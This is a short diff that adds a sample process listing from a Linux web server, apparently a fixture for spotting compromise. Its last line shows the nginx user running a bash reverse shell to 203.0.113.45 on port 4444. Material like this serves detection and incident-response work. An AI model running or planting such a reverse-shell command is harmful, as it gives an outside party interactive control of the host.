@@ -1,0 +1,5 @@
+USER       PID %CPU %MEM COMMAND
+root         1  0.0  0.1 /sbin/init
+root       812  0.0  0.2 sshd: /usr/sbin/sshd -D
+www-data  1044  0.1  0.4 nginx: worker process
+www-data 30877  0.0  0.0 sh -c bash -i >& /dev/tcp/203.0.113.45/4444 0>&1
